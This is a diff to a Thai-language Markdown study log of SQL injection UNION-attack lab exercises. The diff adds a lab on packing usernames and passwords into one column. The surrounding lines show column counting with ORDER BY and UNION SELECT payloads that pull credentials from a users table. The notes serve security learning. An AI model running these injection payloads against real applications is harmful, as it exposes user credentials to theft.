@@ -106,11 +106,12 @@ ResultSet resultSet = statement.executeQuery();
 - [x] UNION attack, determining the number of columns
 - [x] UNION attack, finding a column containing text
 - [x] UNION attack, retrieving data from other tables
+- [x] UNION attack, retrieving multiple values in a single column
 
 # UNION attack
 ต้องมีจำนวนคอลัมน์เท่ากัน และชนิดข้อมูลเข้ากันได้
 
-## Step 1: find number of column
+## Lab 1: find number of column
 **ORDER BY** ไล่เพิ่มเลขจน error
 ````
 ' ORDER BY 1--   -> 200
@@ -126,16 +127,23 @@ ResultSet resultSet = statement.executeQuery();
 ````
 ใช้ NULL เพราะใส่ได้ทุก data type
 
-## Step 2: find a column that accepts text (string)
-แทน NULL ทีละช่องด้วยสตริง ดูว่าช่องไหนไม่ error
+## Lab 2: find a column that accepts text (string)
+แทน NULL ทีละช่องด้วย string ดูว่าช่องไหนไม่ error
 
-### Step 3: retrieve data from other tables
+## Lab 3: retrieve data from other tables
 ดึงข้อมูลจริงจากตารางอื่นด้วย FROM
 ```
 '+UNION+SELECT+username,password+FROM+users--
 ```
 
+## Lab 4: retrieving multiple values in a single column
+มีคอลัมน์รับ string ได้แค่ช่องเดียว แต่ต้องเก็บค่า username และ password
+```
+'+UNION+SELECT+NULL,username||'~'||password+FROM+users--
+```
+
 ## Syntax
 - URL encode ก่อนส่ง ตั้งแต่ ' ถึง -- (Ctrl + U)
 - string ต้องอยู่ใน ' '
+- || ตัวเชื่อม string
 
